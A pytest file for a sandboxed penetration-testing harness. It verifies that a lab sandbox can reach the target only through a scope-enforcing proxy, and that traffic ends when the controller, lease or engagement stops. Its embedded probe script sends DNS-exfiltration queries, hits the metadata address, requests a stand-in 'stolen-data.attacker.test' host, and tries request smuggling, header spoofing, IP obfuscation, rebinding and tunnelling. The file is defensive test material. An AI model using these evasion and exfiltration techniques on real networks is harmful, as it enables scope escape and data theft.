@@ -1,0 +1,435 @@
+# SPDX-License-Identifier: AGPL-3.0-only
+# Copyright (c) 2026 Tuan Anh Tran
+"""M2's "done when", against the real lab. It replaces a lab that is already up, and removes it at the end."""
+
+import base64
+import ctypes
+import json
+import os
+import signal
+import subprocess
+import sys
+import time
+from datetime import datetime, timedelta, timezone
+from pathlib import Path
+
+import pytest
+
+from harness import controller, lab, labnet, signing
+from harness.audit import read_chain
+from harness.containers import APART, LABEL, docker, remove
+from harness.lease import LIMIT_SECONDS
+
+pytestmark = pytest.mark.docker
+
+EXAMPLE = Path(__file__).parents[1] / "examples" / "lab.example.json"
+TRAFFIC = "while :; do curl -s -m 2 -o /dev/null http://app.lab/; sleep 0.05; done"
+
+
+class Lab:
+    def __init__(self, folder):
+        self.folder, self.home, self.count = folder, folder / "home", 0
+        self.trust = signing.TrustStore(self.home / "trust")
+        for name in ("approver", "operator"):
+            fingerprint = signing.generate(folder / name, "")
+            self.trust.add(signing.load_public(folder / f"{name}.pub"), name, fingerprint)
+
+    def manifest(self, seconds=3600):
+        """The lab example, signed, and valid for this many more seconds."""
+        now = datetime.now(timezone.utc)
+        content = json.loads(EXAMPLE.read_text(encoding="utf-8"))
+        content["approver"]["key_id"] = signing.key_id(signing.load_public(self.folder / "approver.pub"))
+        content["valid"] = {"from": f"{now - timedelta(hours=1):%Y-%m-%dT%H:%M:%SZ}",
+                            "until": f"{now + timedelta(seconds=seconds):%Y-%m-%dT%H:%M:%SZ}"}
+        content["limits"]["requests_per_second"] = 20
+        self.count += 1
+        path = self.folder / f"engagement-{self.count}.json"
+        path.write_text(json.dumps(content), encoding="utf-8")
+        signing.sign_manifest(path, path.read_bytes(), signing.load_private(self.folder / "approver.key"))
+        return path
+
+    def start(self, command, **valid):
+        """`harness run` in a process of its own. Its folder is the only one in `runs-<n>`."""
+        path = self.manifest(**valid)
+        runs = self.folder / f"runs-{self.count}"
+        # The interpreter itself: on Windows a virtual environment's python.exe only starts another process.
+        python = getattr(sys, "_base_executable", None) or sys.executable
+        process = subprocess.Popen(
+            [python, "-X", "utf8", "-m", "harness", "run", str(path), "--key", str(self.folder / "operator.key"),
+             "--runs", str(runs), command], stdout=subprocess.PIPE, stderr=subprocess.STDOUT, **APART,
+            env={**os.environ, "HARNESS_HOME": str(self.home), "PYTHONPATH": os.pathsep.join(filter(None, sys.path))})
+        process.runs = runs
+        return process
+
+    def finish(self, process, timeout=60):
+        output = process.communicate(timeout=timeout)[0].decode("utf-8", "replace")
+        print(output)
+        [folder] = process.runs.iterdir()
+        return output, folder
+
+    def log(self, folder):
+        read_chain(folder)
+        return [json.loads(line) for line in (folder / "audit.jsonl").read_text(encoding="ascii").splitlines()]
+
+    def signer(self, folder):
+        found = signing.verify_seal(folder, read_chain(folder), self.trust)
+        return found and found.name
+
+
+@pytest.fixture(scope="module")
+def lab_up(tmp_path_factory):
+    made = Lab(tmp_path_factory.mktemp("engagement"))
+    remove(f"{LABEL}=run")
+    lab.up(made.home / "lab")
+    yield made
+    remove(f"{LABEL}=run")
+    lab.down(made.home / "lab")
+
+
+def app_clock():
+    """The app's own clock, which also stamps its log: no difference between clocks enters the measurements."""
+    return float(docker("exec", "harness-lab-app", "python", "-c", "import time; print(time.time())"))
+
+
+def app_requests(since=0.0):
+    return [entry for entry in lab.contacts("app", "request") if entry["time"] >= since]
+
+
+def wait_for_traffic(since, process=None, count=10):
+    deadline = time.monotonic() + 60
+    while len(app_requests(since)) < count:
+        assert time.monotonic() < deadline and (process is None or process.poll() is None), "no traffic"
+        time.sleep(0.2)
+
+
+# --- nothing leaves except through the proxy ----------------------------------------------------
+
+PROBE = r"""
+import json, socket, subprocess, sys
+CANARY, APP, DNS, PROXY = (json.loads(part) for part in sys.argv[1:5])
+found = {}
+
+def attempt(name, action):
+    try:
+        found[name] = repr(action())
+    except OSError as error:
+        found[name] = "failed: " + type(error).__name__ + " " + str(error.errno)
+
+def connect(address, port, kind=socket.SOCK_STREAM):
+    family = socket.AF_INET6 if ":" in address else socket.AF_INET
+    with socket.socket(family, kind) as sock:
+        sock.settimeout(2)
+        sock.connect((address, port))
+        sock.sendall(b"GET / HTTP/1.0\r\n\r\n")
+        return "SENT"
+
+def query(name, server):
+    family = socket.AF_INET6 if ":" in server else socket.AF_INET
+    with socket.socket(family, socket.SOCK_DGRAM) as sock:
+        sock.settimeout(4)
+        labels = b"".join(bytes([len(part)]) + part.encode() for part in name.split("."))
+        sock.sendto(b"\x12\x34\x01\0\0\x01\0\0\0\0\0\0" + labels + b"\0\0\x01\0\x01", (server, 53))
+        answer = sock.recv(512)
+        if not answer[6] and not answer[7]:
+            raise OSError(answer[3] & 15, "no records")
+        return answer
+
+for address in CANARY + APP:
+    for port in (80, 443, 53, 8080):
+        attempt(f"tcp {address} {port}", lambda: connect(address, port))
+    for port in (53, 443, 9999):
+        attempt(f"udp {address} {port}", lambda: connect(address, port, socket.SOCK_DGRAM))
+for address in PROXY + ["169.254.169.254", "192.0.2.1"]:
+    attempt(f"tcp {address} 8080", lambda: connect(address, 8080))
+for server in ["127.0.0.11"] + DNS:
+    for name in ("canary.lab", "app.lab", "stolen-data.canary.lab"):
+        attempt(f"dns {name} {server}", lambda: query(name, server))
+attempt("getaddrinfo", lambda: socket.getaddrinfo("canary.lab", 80))
+attempt("raw socket", lambda: socket.socket(socket.AF_INET, socket.SOCK_RAW, socket.IPPROTO_ICMP))
+
+if len(sys.argv) > 5:
+    def curl(name, *arguments):
+        done = subprocess.run(["curl", "-sS", "-m", "10", "-w", " %{http_code}", *arguments], capture_output=True, text=True)
+        found["proxy " + name] = done.stdout[-200:] + done.stderr[-200:]
+    v4, v6 = CANARY
+    curl("in scope", "http://app.lab/api/notes/2")
+    curl("in scope over TLS", "https://app.lab/api/notes/2")
+    curl("in scope over IPv6", "https://v6.lab/api/notes/2")
+    curl("canary by name", "http://canary.lab/")
+    curl("canary by name over TLS", "https://canary.lab/")
+    curl("canary by address", f"http://{v4}/")
+    curl("canary by address over TLS", "-k", f"https://{v4}/")
+    curl("canary by IPv6 address", f"http://[{v6}]/")
+    curl("canary on another port", "http://canary.lab:8080/")
+    curl("canary by a disguised address", f"http://{int.from_bytes(socket.inet_aton(v4), 'big')}/")
+    curl("tunnel to the canary", "-p", "telnet://canary.lab:8080")
+    curl("redirect", "-L", "http://app.lab/go?to=http://canary.lab/")
+    curl("redirect over TLS", "-L", f"https://app.lab/go?to=https://{v4}/")
+    curl("host header", "-H", "Host: canary.lab", "http://app.lab/")
+    curl("port out of scope", "http://app.lab:8080/")
+    curl("denied path", "http://app.lab/payment/refund")
+    curl("method in a header", "-X", "POST", "-H", "X-HTTP-Method-Override: DELETE", "http://app.lab/api/notes/2")
+    hidden = "DELETE /payment/refund HTTP/1.1\r\nHost: app.lab\r\n\r\n"
+    curl("request hidden in a GET", "-X", "GET", "--data-binary", hidden, "http://app.lab/")
+    curl("request hidden in chunks", "-H", "Transfer-Encoding: chunked", "--data-binary", hidden, "http://app.lab/")
+    curl("name with data in it", "http://stolen-data.attacker.test/")
+    curl("canary next to the app", "http://mixed.lab/")
+    for number in range(8):
+        curl(f"rebinding {number}", "http://rebind.lab/")
+    curl("the proxy itself", f"http://{PROXY[0]}:8080/")
+    curl("mitmproxy's own page", "http://mitm.it/")
+print("RESULT" + json.dumps(found))
+"""
+
+
+def probe(*more):
+    arguments = [json.dumps(list(part)) for part in (labnet.CANARY, labnet.APP, labnet.DNS, labnet.PROXY)] + list(more)
+    code = base64.b64encode(PROBE.encode()).decode()
+    return f"echo {code} | base64 -d > /tmp/probe.py; python /tmp/probe.py " + " ".join(f"'{part}'" for part in arguments)
+
+
+def results(output):
+    return json.loads(next(line for line in output.splitlines() if line.startswith("RESULT"))[len("RESULT"):])
+
+
+def test_nothing_leaves_the_sandbox_except_through_the_proxy(lab_up):
+    before = app_clock()
+    output, folder = lab_up.finish(lab_up.start(probe("and through the proxy")), timeout=110)
+    found = results(output)
+    direct = {name: result for name, result in found.items() if not name.startswith("proxy ")}
+    assert len(direct) > 40 and {name for name, result in direct.items() if not result.startswith("failed")} == set()
+
+    through = {name.removeprefix("proxy "): result for name, result in found.items() if name.startswith("proxy ")}
+    allowed = {"in scope", "in scope over TLS", "in scope over IPv6", "canary next to the app", "request hidden in chunks"}
+    rebinding = {name: result for name, result in through.items() if name.startswith("rebinding")}
+    for name, result in through.items():
+        if name in allowed:
+            assert result.endswith(" 200"), (name, result)
+        elif name not in rebinding:
+            assert "refused by the harness" in result or name == "tunnel to the canary", (name, result)
+    assert "canary" not in through["tunnel to the canary"]
+    # Every second answer names the canary. Those are refused; none is followed.
+    assert sum(result.endswith(" 200") for result in rebinding.values()) == 4
+    assert sum("address_out_of_scope" in result for result in rebinding.values()) == 4
+
+    assert lab.contacts("canary") == []
+    requests = app_requests(before)
+    logged = [entry["data"] for entry in lab_up.log(folder) if entry["event"] == "request"]
+    assert requests and all(entry["engagement"] == ["LAB-001"] for entry in requests)
+    assert len(requests) == sum(entry["allowed"] for entry in logged)
+    assert {entry["method"] for entry in requests} <= {"GET", "POST"} and "/payment/refund" not in {entry["path"] for entry in requests}
+    # The name server heard only the names in scope, all from the proxy.
+    names = {entry["name"] for entry in lab.contacts("dns", "query") if entry["time"] >= before}
+    assert names == {"app.lab", "v6.lab", "mixed.lab", "rebind.lab"}
+    assert lab_up.signer(folder) == "operator"
+
+
+def test_control_the_same_probe_reaches_the_canary_from_the_labs_network(lab_up):
+    """Without this, 0 contacts could just mean that the canary does not notice anything."""
+    assert lab.contacts("canary") == []
+    try:
+        output = docker("run", "--rm", "--network", lab.NETWORK, "--dns", labnet.DNS[0], "--entrypoint", "sh",
+                        lab.image("sandbox"), "-c", probe(), timeout=110)
+        contacts = {(entry["event"], entry["port"], ":" in entry["peer"].removeprefix("::ffff:"))
+                    for entry in lab.contacts("canary", "connection", "datagram")}
+        assert {("connection", port, v6) for port in (53, 80, 443, 8080) for v6 in (False, True)} <= contacts
+        assert {("datagram", port, v6) for port in (53, 443, 9999) for v6 in (False, True)} <= contacts
+        assert not results(output)["dns stolen-data.canary.lab 127.0.0.11"].startswith("b'")
+        assert "stolen-data.canary.lab" in {entry["name"] for entry in lab.contacts("dns", "query")}
+    finally:
+        lab.up(lab_up.home / "lab")  # the canary counts from zero again
+
+
+def test_the_containers_have_no_rights_and_no_secrets(lab_up):
+    process = lab_up.start("grep -E 'Cap(Eff|Bnd)|NoNewPrivs' /proc/self/status; id -u; touch /x 2>&1; env; ls -R /ca; sleep 6")
+    try:
+        deadline = time.monotonic() + 60
+        while not (names := docker("ps", "--filter", f"label={LABEL}=run", "--format", "{{.Names}}").split()) or len(names) < 2:
+            assert time.monotonic() < deadline
+            time.sleep(0.2)
+        for name in names:
+            found = json.loads(docker("inspect", name))[0]
+            host = found["HostConfig"]
+            assert host["CapDrop"] == ["ALL"] and not host["Privileged"] and host["ReadonlyRootfs"], name
+            assert not found["NetworkSettings"]["Ports"] and found["Config"]["User"] == "65532:65532", name
+            assert all(not mount["RW"] and "docker.sock" not in mount["Source"] for mount in found["Mounts"]), name
+        [sandbox] = [name for name in names if name.endswith("sandbox")]
+        found = json.loads(docker("inspect", sandbox))[0]
+        assert [mount["Destination"] for mount in found["Mounts"]] == ["/ca"] and len(found["NetworkSettings"]["Networks"]) == 1
+    finally:
+        output, _ = lab_up.finish(process)
+    assert output.count("0000000000000000") == 2 and "NoNewPrivs:\t1" in output and "65532" in output
+    assert "Read-only file system" in output and "PRIVATE KEY" not in output
+
+
+# --- the end of the controller is the end of the traffic ------------------------------------------
+
+
+def suspend(process):
+    if sys.platform == "win32":
+        assert ctypes.windll.ntdll.NtSuspendProcess(int(process._handle)) == 0
+    else:
+        process.send_signal(signal.SIGSTOP)
+
+
+def resume(process):
+    if sys.platform == "win32":
+        assert ctypes.windll.ntdll.NtResumeProcess(int(process._handle)) == 0
+    else:
+        process.send_signal(signal.SIGCONT)
+
+
+def stop(process):
+    process.send_signal(signal.CTRL_BREAK_EVENT if sys.platform == "win32" else signal.SIGINT)
+
+
+def assert_traffic_ends(since):
+    """No request reaches the app later than 6 s after `since`, although something in the sandbox keeps trying."""
+    time.sleep(LIMIT_SECONDS + 3)
+    last = max(entry["time"] for entry in app_requests()) - since
+    print(f"last request {last:.2f} s after the controller was hit")
+    assert last <= LIMIT_SECONDS
+    return last
+
+
+def running(kind):
+    return [name for name in docker("ps", "--filter", f"label={LABEL}=run", "--format", "{{.Names}}").split() if name.endswith(kind)]
+
+
+@pytest.mark.parametrize("hit", [suspend, subprocess.Popen.kill], ids=["paused", "killed"])
+def test_traffic_ends_when_the_controller_is(lab_up, hit):
+    started = app_clock()
+    process = lab_up.start(TRAFFIC)
+    try:
+        wait_for_traffic(started, process)
+        since = app_clock()
+        hit(process)
+        assert_traffic_ends(since)
+        assert running("proxy") == []
+        [sandbox] = running("sandbox")  # still there and still trying, but there is no way out
+        assert "failed" in docker("exec", sandbox, "sh", "-c", "curl -s -m 3 http://app.lab/ || echo failed")
+        if hit is suspend:
+            resume(process)
+            output, folder = lab_up.finish(process)
+            assert "ended: proxy_stopped" in output and lab_up.signer(folder) == "operator"
+            assert running("") == []
+        else:
+            process.wait(10)
+            [folder] = process.runs.iterdir()
+            assert lab_up.log(folder) and lab_up.signer(folder) is None  # intact, and visibly never finished
+    finally:
+        process.kill()
+        remove(f"{LABEL}=run")
+
+
+def test_traffic_ends_when_the_operator_stops_the_run(lab_up):
+    started = app_clock()
+    process = lab_up.start(TRAFFIC)
+    try:
+        wait_for_traffic(started, process)
+        since = app_clock()
+        stop(process)
+        assert_traffic_ends(since)
+        output, folder = lab_up.finish(process)
+        assert "ended: stopped_by_operator" in output and lab_up.signer(folder) == "operator"
+        assert f"final hash {read_chain(folder).head}" in output
+        assert running("") == [] and list(folder.iterdir()) and not (folder / "shared").exists()
+    finally:
+        process.kill()
+        remove(f"{LABEL}=run")
+
+
+def test_traffic_ends_when_the_engagement_does(lab_up):
+    started = app_clock()
+    process = lab_up.start(TRAFFIC, seconds=12)
+    output, folder = lab_up.finish(process)
+    assert "ended: expired" in output and lab_up.signer(folder) == "operator"
+    assert len(app_requests(started)) > 5
+    assert max(entry["time"] for entry in app_requests()) - started < 13.5
+
+
+@pytest.fixture
+def in_process(lab_up):
+    """Runs the controller inside this process, so that a test can break a part of it."""
+    from harness.cli import main
+
+    def execute(command):
+        path = lab_up.manifest()
+        runs = lab_up.folder / f"runs-{lab_up.count}"
+        before = {name: signal.getsignal(getattr(signal, name)) for name in ("SIGINT", "SIGTERM", "SIGBREAK", "SIGHUP")
+                  if hasattr(signal, name)}
+        try:
+            code = main(["run", str(path), "--key", str(lab_up.folder / "operator.key"), "--runs", str(runs), command])
+        finally:
+            for name, handler in before.items():
+                signal.signal(getattr(signal, name), handler)
+        return code, next(runs.iterdir())
+    os.environ["HARNESS_HOME"] = str(lab_up.home)
+    yield execute
+    del os.environ["HARNESS_HOME"]
+    remove(f"{LABEL}=run")
+
+
+def test_the_lease_alone_is_enough_to_end_the_traffic(lab_up, in_process, monkeypatch, capsys):
+    """The controller goes on answering the proxy; only the renewals stop."""
+    renewals = []
+
+    class Stalling(controller.Lease):
+        def renew(self):
+            if len(renewals) < 4:
+                super().renew()
+                renewals.append(app_clock() if self._number > 4 else None)
+    monkeypatch.setattr(controller, "Lease", Stalling)
+    started = app_clock()
+    code, folder = in_process(TRAFFIC)
+    assert code == 1 and "ended: proxy_stopped" in capsys.readouterr().out
+    requests = [entry["time"] for entry in app_requests(started)]
+    # Renewed at about 0, 2 and 4 s after the start, so the traffic has to be over by about 10 s.
+    assert len(requests) > 5 and max(requests) - started < 4 + LIMIT_SECONDS + 2
+    assert lab_up.signer(folder) == "operator"
+
+
+def test_a_log_that_cannot_be_written_ends_the_run(lab_up, in_process, monkeypatch, capsys):
+    broken_at = []
+
+    class Breaking(controller.AuditLog):
+        def append(self, actor, event, **data):
+            if self.chain.entries == 15 and not broken_at:
+                broken_at.append(app_clock())
+                os.close(self._file.fileno())
+            super().append(actor, event, **data)
+
+        def close(self):
+            try:
+                return super().close()
+            except OSError:
+                return self._chain
+    monkeypatch.setattr(controller, "AuditLog", Breaking)
+    started = app_clock()
+    code, folder = in_process(TRAFFIC)
+    assert code == 1 and "audit_failed" in capsys.readouterr().err
+    logged = [entry for entry in lab_up.log(folder) if entry["event"] == "request"]
+    requests = app_requests(started)
+    # The request that could not be logged never left, nor did any after it.
+    assert len(broken_at) == 1 and len(requests) == len(logged) == 12
+    assert max(entry["time"] for entry in requests) <= broken_at[0]
+    assert running("") == [] and not (folder / signing.SEAL_NAME).exists()
+
+
+def test_a_target_outside_the_lab_is_refused_before_anything_starts(lab_up, capsys, monkeypatch):
+    from harness.cli import main
+    path = lab_up.manifest()
+    content = json.loads(path.read_text(encoding="utf-8"))
+    content["scope"]["allow"].append({"host": "example.com", "ports": [443]})
+    path.write_text(json.dumps(content), encoding="utf-8")
+    signing.signature_path(path).unlink()
+    signing.sign_manifest(path, path.read_bytes(), signing.load_private(lab_up.folder / "approver.key"))
+    monkeypatch.setenv("HARNESS_HOME", str(lab_up.home))
+    runs = lab_up.folder / "never"
+    assert main(["run", str(path), "--key", str(lab_up.folder / "operator.key"), "--runs", str(runs), "true"]) == 1
+    assert "not_the_lab" in capsys.readouterr().err and not runs.exists()
+
+
+def test_the_canary_was_never_reached(lab_up):
+    """Last in this file: counts every run since the control."""
+    assert lab.contacts("canary") == []
